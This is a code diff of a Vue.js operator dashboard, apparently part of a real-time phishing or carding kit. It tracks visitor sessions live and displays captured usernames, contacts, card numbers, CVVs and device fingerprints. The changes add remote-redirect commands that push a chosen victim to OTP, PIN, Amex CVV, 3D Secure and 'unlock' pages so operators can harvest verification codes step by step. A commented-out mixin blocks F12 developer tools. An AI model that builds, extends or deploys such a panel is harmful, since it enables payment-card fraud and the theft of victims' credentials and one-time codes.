@@ -55,10 +55,10 @@
                 <span class="record-id">#{{ scope.row.id }}</span>
                 <span class="time-ago">{{ scope.row.timeAgo }}</span>
                 <el-tag size="mini" type="info" effect="plain" class="session-tag">
-                  会话: {{ scope.row.session_id.substring(0, 10) }}...
+                  会话: {{ scope.row.session_id }}
                 </el-tag>
                 <el-tag size="mini" type="warning" effect="dark" class="track-tag">
-                  ID: {{ scope.row.track_id.substring(scope.row.track_id.length - 4) }}
+                  ID: {{ scope.row.track_id }}
                 </el-tag>
               </div>
             </template>
@@ -72,18 +72,6 @@
                 </el-tag>
                 <span class="primary-card-info" :class="{'submitted-status': scope.row.status.includes('提交')}">
                     页面: **{{ scope.row.page || '未知' }}**
-                </span>
-              </div>
-              <div class="ip-location-row">
-                <span class="info-label-v2">IP:</span>
-                <span class="ip-address-v2">{{ scope.row.userIp }}</span>
-                <span class="location-tag-v2" v-if="!scope.row.isOffline">
-                  <i class="el-icon-location-outline"></i>
-                  在地扯
-                </span>
-                <span class="offline-tag-v2" v-else>
-                    <i class="el-icon-alarm-clock"></i>
-                    **{{ formatOfflineTime(scope.row.lastActive) }}**
                 </span>
               </div>
             </template>
@@ -137,21 +125,6 @@
           </el-table-column>
 
 
-          <el-table-column width="180">
-            <template slot-scope="scope">
-              <div class="user-contact-group">
-                <div class="info-item">
-                  <span class="info-label-v2">用户:</span>
-                  <span class="info-value-v2 user-name-val">{{ scope.row.username || 'N/A' }}</span>
-                </div>
-                <div class="info-item">
-                  <span class="info-label-v2">联系:</span>
-                  <span class="info-value-v2 contact-val">{{ scope.row.contact || 'N/A' }}</span>
-                </div>
-              </div>
-            </template>
-          </el-table-column>
-
           <el-table-column width="180" align="center">
             <template slot-scope="scope">
               <div class="action-buttons-group">
@@ -167,6 +140,14 @@
                     <el-dropdown-item command="登录页">登录页</el-dropdown-item>
                     <el-dropdown-item command="账单页/信息页">账单页/信息页</el-dropdown-item>
                     <el-dropdown-item command="填卡页">填卡页</el-dropdown-item>
+                    <el-dropdown-item command="验证码验证">验证码验证</el-dropdown-item>
+                    <el-dropdown-item command="登录验证码验证">登录验证码验证</el-dropdown-item>
+                    <el-dropdown-item command="APP验证">APP验证</el-dropdown-item>
+                    <el-dropdown-item command="PIN验证">PIN验证</el-dropdown-item>
+                    <el-dropdown-item command="运通CVV验证">运通CVV验证</el-dropdown-item>
+                    <el-dropdown-item command="拨号验证">拨号验证</el-dropdown-item>
+                    <el-dropdown-item command="3D Secure验证">3D Secure验证</el-dropdown-item>
+                    <el-dropdown-item command="解除使用限制页">解除使用限制页</el-dropdown-item>
                     <el-dropdown-item divided command="跳转完成" style="color: green; font-weight: bold;">跳转完成</el-dropdown-item>
                   </el-dropdown-menu>
                 </el-dropdown>
@@ -273,10 +254,13 @@
             style="margin-bottom: 15px;"
           ></el-alert>
 
-          <h4>浏览器 UA</h4>
-          <p class="ua-text">{{ currentCard.user_agent || 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)...' }}</p>
-          <h4>设备详情 (IP: {{ currentCard.userIp }})</h4>
-          <p class="device-json-text">{{ currentCard.device_info_display || '{"标签":"pc", "平台":"win32", ...}' }}</p>
+          <h4>🧭 浏览器 UA</h4>
+          <p class="ua-text">{{ currentCard.user_agent || 'N/A' }}</p>
+
+          <el-divider></el-divider>
+
+          <h4>💻 设备详情 (IP: {{ currentCard.userIp || 'N/A' }})</h4>
+          <pre class="device-json-text">{{ currentCard.device_info_display || '{}' }}</pre>
         </div>
 
       </div>
@@ -291,19 +275,24 @@
 <script>
 import Stomp from 'stompjs';
 import SockJS from 'sockjs-client';
-// 假设您已经将 F12OnlyBlockerMixin.js 引入到项目中
 // import F12OnlyBlockerMixin from './F12OnlyBlockerMixin';
 
-// 🚀 优化点 1: 增大离线判定阈值到 60 秒
-const OFFLINE_THRESHOLD_MS = 60 * 1000;
 // 提交通知节流时间: 5 秒内不再重复提示同一 session 的提交
 const SUBMIT_NOTIFICATION_THROTTLE_MS = 5 * 1000;
 
-// 🎯 定义跳转 URL 映射表
+// 🎯 定义跳转 URL 映射表（请根据您的实际环境修改这些 URL）
 const PAGE_URL_MAP = {
-  '登录页': 'http://www.baidu.com',
-  '账单页/信息页': 'http://google.com',
-  '填卡页': 'http://bing.com',
+  '登录页': 'http://localhost:8080/login',
+  '账单页/信息页': 'http://localhost:8080/info',
+  '填卡页': 'http://localhost:8080/card',
+  '验证码验证': 'http://localhost:8080/otp',
+  '登录验证码验证': 'http://localhost:8080/loginotp',
+  'APP验证': 'http://localhost:8080/appauth',
+  'PIN验证': 'http://localhost:8080/pin',
+  '运通CVV验证': 'http://localhost:8080/amexcvv',
+  '拨号验证': 'http://localhost:8080/dial',
+  '3D Secure验证': 'http://localhost:8080/3ds',
+  '解除使用限制页': 'http://localhost:8080/unlimit',
   '跳转完成': 'http://localhost:8080/success'
 };
 
@@ -312,30 +301,20 @@ const COMMAND_DESTINATION = '/app/command';
 
 // 辅助函数：将ISO时间戳转换为“X小时前”的格式
 function timeAgo(dateString) {
-  // ... (保持不变)
   const seconds = Math.floor((new Date() - new Date(dateString)) / 1000);
 
-  if (seconds < 60) {
-    return Math.floor(seconds) + "秒前";
-  }
-
-  let interval = seconds / 60; // 转换为分钟
-  if (interval < 60) {
-    return Math.floor(interval) + "分钟前";
-  }
-
-  interval = seconds / 3600; // 转换为小时
-  if (interval < 24) {
-    return Math.floor(interval) + "小时前";
-  }
-
-  interval = seconds / (3600 * 24); // 转换为天
+  if (seconds < 60) return Math.floor(seconds) + "秒前";
+  let interval = seconds / 60;
+  if (interval < 60) return Math.floor(interval) + "分钟前";
+  interval = seconds / 3600;
+  if (interval < 24) return Math.floor(interval) + "小时前";
+  interval = seconds / (3600 * 24);
   return Math.floor(interval) + "天前";
 }
 
 export default {
   name: 'AccessControlTable',
-  // mixins: [F12OnlyBlockerMixin], // 如果您想禁用 F12 快捷键，请解除这行注释
+  // mixins: [F12OnlyBlockerMixin],
   data() {
     return {
       onlineCount: 0,
@@ -344,17 +323,16 @@ export default {
       cardViewMode: 'regular',
 
       timeUpdateInterval: null,
-      // 🚀 优化点 3: 用于提交通知节流
       lastNotificationTime: {},
 
       // WebSocket 状态和配置
       ws: null,
       wsUrl: 'http://localhost:8080/ws/tracker',
-      sessionId: null,
+      session_id: null,
       currentPage: null,
       stompClient: null,
       isWsConnected: false,
-      stompSubscription: null, // 🚀 优化点 2: 存储订阅对象
+      stompSubscription: null,
 
       tableData: [],
     };
@@ -363,18 +341,13 @@ export default {
   mounted() {
     this.connectWebSocket();
     this.startTimeUpdater();
-    // 全局监听浏览器关闭/卸载事件
     window.addEventListener('beforeunload', this.handleBeforeUnload);
   },
 
   beforeDestroy() {
-    // 移除监听
     window.removeEventListener('beforeunload', this.handleBeforeUnload);
-
-    // 组件销毁时，主动发送关闭通知
     this.sendClosingNotification();
 
-    // 🚀 优化点 2: 确保在断开连接前取消订阅
     if (this.stompSubscription) {
       this.stompSubscription.unsubscribe();
       this.stompSubscription = null;
@@ -388,13 +361,8 @@ export default {
   },
 
   methods: {
-    // ----------------------------------------------------
-    // 🌟 核心新功能：点击复制文本 (保持不变)
-    // ----------------------------------------------------
     copyToClipboard(text, fieldName = '内容') {
       if (!text) return;
-      // ... (复制逻辑不变)
-
       const el = document.createElement('textarea');
       el.value = text;
       el.setAttribute('readonly', '');
@@ -424,14 +392,13 @@ export default {
         selection.addRange(selected);
       }
     },
-    // ----------------------------------------------------
 
     sendClosingNotification() {
-      if (this.stompClient && this.isWsConnected && this.sessionId && this.currentPage) {
+      if (this.stompClient && this.isWsConnected && this.session_id && this.currentPage) {
 
         const closeMessage = {
           event: 'ClientClosing',
-          session_id: this.sessionId,
+          session_id: this.session_id,
           page: this.currentPage,
           timestamp: new Date().toISOString()
         };
@@ -443,11 +410,9 @@ export default {
         }
       }
     },
-
     handleBeforeUnload() {
       this.sendClosingNotification();
     },
-
     formatCardNumber(number) {
       if (!number) return '';
       return number.replace(/\D/g, '').replace(/(\d{4})/g, '$1 ').trim();
@@ -477,7 +442,10 @@ export default {
     },
 
     connectWebSocket() {
-      let socket = new SockJS(this.wsUrl);
+      // 🚨 核心前端修正：将 session_id 作为查询参数附加到 WS URL
+      const fullWsUrl = this.wsUrl + "?session_id=" + this.session_id;
+
+      let socket = new SockJS(fullWsUrl); // 使用包含参数的 URL
       this.stompClient = Stomp.over(socket);
       this.stompClient.debug = null;
 
@@ -485,20 +453,46 @@ export default {
         this.isWsConnected = true;
         this.$message.success('STOMP 连接成功!');
 
-        // 🚀 优化点 2: 确保只订阅一次
         if (!this.stompSubscription) {
           this.stompSubscription = this.stompClient.subscribe('/topic/updates', (message) => {
             this.handleWsData(JSON.parse(message.body));
           });
         }
+        // 2. 🌟 核心：连接成功后，立即同步数据
+        this.syncDataFromBackend();
       }, (error) => {
         this.isWsConnected = false;
         console.error('STOMP 连接失败:', error);
-        // 如果不是主动断开，则尝试重连
         if (error.command !== 'DISCONNECT') {
           setTimeout(this.connectWebSocket, 5000);
         }
       });
+    },
+
+    /**
+     * 🌟 核心方法：清除本地数据并请求后端重新同步所有活跃会话
+     */
+    syncDataFromBackend() {
+      // 1. 清空当前表格数据，准备接收新的历史记录
+      this.tableData = [];
+      this.checkOfflineStatus(); // 重置在线计数
+
+      if (this.stompClient && this.isWsConnected) {
+        // 2. 发送请求历史数据的消息到 /app/request_history
+        try {
+          this.stompClient.send("/app/request_history", {}, JSON.stringify({
+            request_type: "refresh_sync",
+            timestamp: new Date().toISOString()
+          }));
+          this.$message.info('已发送数据同步请求，正在从 Redis 加载活跃会话...');
+          console.log("已发送历史数据请求。");
+        } catch (e) {
+          this.$message.error(`数据同步请求失败: ${e.message}`);
+          console.error("无法发送历史请求:", e);
+        }
+      } else {
+        this.$message.warning('WebSocket 未连接，请稍后再试或重新连接。');
+      }
     },
 
     startTimeUpdater() {
@@ -516,27 +510,14 @@ export default {
     },
 
     checkOfflineStatus() {
-      const now = Date.now();
       let onlineCount = 0;
 
-      this.tableData.forEach((row, index) => {
-        if (!row.lastActive) {
-          return;
-        }
-
-        const lastActiveMs = new Date(row.lastActive).getTime();
-        const timeSinceLastActive = now - lastActiveMs;
-
-        // 🚀 优化点 1: 使用更大的离线阈值
-        if (timeSinceLastActive > OFFLINE_THRESHOLD_MS && !row.isOffline) {
-          row.isOffline = true;
-          row.status = `状态: 已离线 (超时检测)`;
-          this.$set(this.tableData, index, row);
-        }
-
+      this.tableData.forEach((row) => {
+        // 仅基于后端发来的 isOffline 状态计算在线人数
         if (!row.isOffline) {
           onlineCount++;
         }
+        // 🚨 移除：不再进行 timeSinceLastActive > OFFLINE_THRESHOLD_MS 的判断
       });
 
       this.onlineCount = onlineCount;
@@ -558,7 +539,6 @@ export default {
       });
     },
 
-    // 🌟 辅助函数：将英文字段名翻译成中文
     getChineseFieldName(field) {
       const map = {
         'username': '用户名',
@@ -566,7 +546,6 @@ export default {
         'contact': '联系方式',
         'card_number': '卡号',
         'cvv': 'CVV',
-        // 可以继续添加更多字段
       };
       return map[field] || field;
     },
@@ -574,9 +553,10 @@ export default {
     handleWsData(data) {
       if (!data || !data.session_id || !data.page) return;
 
+      // 接收到的数据中包含所有字段，包括 user_agent, platform, screen_size 等设备信息
       const { event, session_id, page, field, value, data: formData, timestamp } = data;
 
-      this.sessionId = session_id;
+      this.session_id = session_id;
       this.currentPage = page;
 
       let rowIndex = this.tableData.findIndex(row =>
@@ -586,8 +566,10 @@ export default {
       const isNewRecord = rowIndex === -1;
 
       if (isNewRecord && event !== 'Offline' && event !== 'ClientClosing') {
+        // ** 🌟 优化点 1: 创建新记录时，将整个 data 对象合并进去 🌟 **
+        // 这样可以确保 PageLoad 事件中发送的所有设备信息（user_agent, screen_size等）
+        // 在记录创建时就包含在内。
         row = {
-          // ... (新增记录逻辑不变)
           id: Math.max(0, ...this.tableData.map(r => r.id)) + 1,
           session_id: session_id,
           track_id: `${session_id}-${page}`,
@@ -596,19 +578,23 @@ export default {
           timeAgo: '实时',
           status: `进入 [${page}]`,
           userIp: data.user_ip || '后端获取中...',
-          username: '',
-          contact: '',
-          card_number: '',
-          cvv: '',
-          lastActiveField: '',
-          lastActiveValue: '',
+          username: '', contact: '', card_number: '', cvv: '',
+          lastActiveField: '', lastActiveValue: '',
           lastActive: timestamp,
           isOffline: false,
+
+          // 将 data 对象中的所有字段（包括设备信息）合并到新记录中
+          ...data
         };
         this.tableData.unshift(row);
         rowIndex = 0;
       } else if (rowIndex !== -1) {
         row = this.tableData[rowIndex];
+
+        // ** 🌟 优化点 2: 对于现有记录，任何事件都尝试更新设备信息 🌟 **
+        // 即使是 InputUpdate，如果后端也捎带了 user_agent/platform，也能保持最新
+        // 主要是为了防止监控台先连接，但 PageLoad 消息丢失，后续消息中包含设备信息时可以补充
+        Object.assign(row, data);
       }
 
       // ** 关键：处理服务器发来的离线通知 **
@@ -653,7 +639,6 @@ export default {
             row.lastActiveField = '表单提交完成';
             row.lastActiveValue = '';
 
-            // 🚀 优化点 3: 提交通知节流逻辑
             const now = Date.now();
             const lastTime = this.lastNotificationTime[session_id] || 0;
 
@@ -664,7 +649,6 @@ export default {
                 type: 'warning',
                 duration: 5000
               });
-              // 更新通知时间
               this.lastNotificationTime[session_id] = now;
             } else {
               console.warn(`忽略了来自 ${session_id} 的重复提交通知。`);
@@ -676,7 +660,6 @@ export default {
         this.checkOfflineStatus();
       }
     },
-    // ... (其他方法保持不变)
 
     hasCardInfo(row) {
       return !!row.card_number || !!row.cvv;
@@ -691,38 +674,71 @@ export default {
     },
 
     handleViewCard(row) {
+      // 🌟 核心优化：构造更清晰、完整的设备信息展示 JSON
+      const deviceJson = {
+        "平台/系统": row.platform || 'N/A',
+        "屏幕分辨率": row.screen_size || 'N/A',
+        "视口尺寸": row.viewport_size || 'N/A',
+        "语言": row.language || 'N/A',
+        "时区偏移 (分钟)": row.timezone_offset || 'N/A',
+        "颜色深度 (位)": row.color_depth || 'N/A',
+        "支持WebGL": row.has_webgl ? '是' : '否',
+        "支持Cookie": row.has_cookies ? '是' : '否'
+      };
+
       this.currentCard = {
         ...row,
         bin: row.bin || (row.card_number ? row.card_number.substring(0, 6) : 'N/A'),
-        user_agent: row.user_agent || 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)...',
-        device_info_display: row.device_info_display || JSON.stringify({
-          "标签": "pc",
-          "平台": "win32",
-          "分辨率": "2560x1323"
-        }, null, 2).replace(/\n\s*/g, ' '),
+        user_agent: row.user_agent || 'N/A (无 PageLoad 信息)',
+        // 将设备 JSON 格式化以便在 <pre> 中展示
+        device_info_display: JSON.stringify(deviceJson, null, 2),
       };
+
       this.cardViewMode = 'regular';
       this.cardDialogVisible = true;
     },
 
     handleDeleteOfflineData() {
-      const initialCount = this.tableData.length;
+      const offlineRecords = this.tableData.filter(row => row.isOffline);
 
-      this.tableData = this.tableData.filter(row => !row.isOffline);
-
-      const deletedCount = initialCount - this.tableData.length;
-
-      if (deletedCount > 0) {
-        this.onlineCount = this.tableData.length;
-        this.$message.success(`成功删除 ${deletedCount} 条离线数据!`);
-      } else {
-        this.$message.info('当前没有离线数据可供删除。');
+      if (offlineRecords.length === 0) {
+        this.$message.info('当前没有需要清除的离线数据。');
+        return;
       }
+
+      // 1. 提取所有离线记录的 session_id
+      const offlineSessionIds = offlineRecords.map(row => row.session_id);
+
+      // 2. 🌟 核心：通知后端清除 Redis 缓存
+      if (this.stompClient && this.isWsConnected) {
+        try {
+          const clearCommand = {
+            sessionIds: offlineSessionIds
+          };
+
+          this.stompClient.send("/app/clear_offline", {}, JSON.stringify(clearCommand));
+          this.$message.success(`已通知后端清理 ${offlineRecords.length} 条离线会话记录.`);
+        } catch (e) {
+          this.$message.error(`通知后端清理失败: ${e.message}`);
+        }
+      } else {
+        this.$message.warning('WebSocket 未连接，无法通知后端清理 Redis。');
+      }
+
+      // 3. 在前端立即清除这些离线记录
+      this.tableData = this.tableData.filter(row => !row.isOffline);
+      this.checkOfflineStatus(); // 刷新在线计数
     },
 
-    handleRefresh() { this.$message.info('数据已刷新'); },
+    /**
+     * 刷新按钮事件处理
+     */
+    handleRefresh() {
+      this.syncDataFromBackend();
+    },
     handleSettings() { this.$message.info('打开设置窗口'); },
     handleUserProfile() { this.$message.info('打开用户资料/退出菜单'); },
+
     // 🌟 核心：实现远程跳转指令发送逻辑
     handleTransfer(row, pageName) {
       if (!this.stompClient || !this.isWsConnected) {
@@ -741,8 +757,8 @@ export default {
       const remoteCommand = {
         event: 'RemoteCommand',
         command: 'Redirect',
-        sessionId: row.session_id, // 关键：指定目标用户
-        targetUrl: targetUrl,
+        session_id: row.session_id, // 关键：指定目标用户
+        target_url: targetUrl,
         timestamp: new Date().toISOString()
       };
 
@@ -771,6 +787,18 @@ $bg-color-light: #f4f6f9;
 $card-bg: #ffffff;
 $text-light: #606266;
 $text-dark: #303133;
+
+/* 您需要确保您的 CSS 样式中包含以下内容，以支持优化后的弹窗展示 */
+.card-details-dialog-v2 .device-json-text {
+  font-family: monospace; /* 保持代码字体 */
+  white-space: pre-wrap; /* 保持换行 */
+  background-color: #f7f9fc;
+  padding: 10px;
+  border-radius: 4px;
+  font-size: 13px;
+  border: 1px solid #eee;
+  overflow-x: auto; /* 防止 JSON 过长导致布局溢出 */
+}
 
 .nx-access-control-page.modern-flat-ui {
   padding: 0; background-color: $bg-color-light; min-height: 100vh;
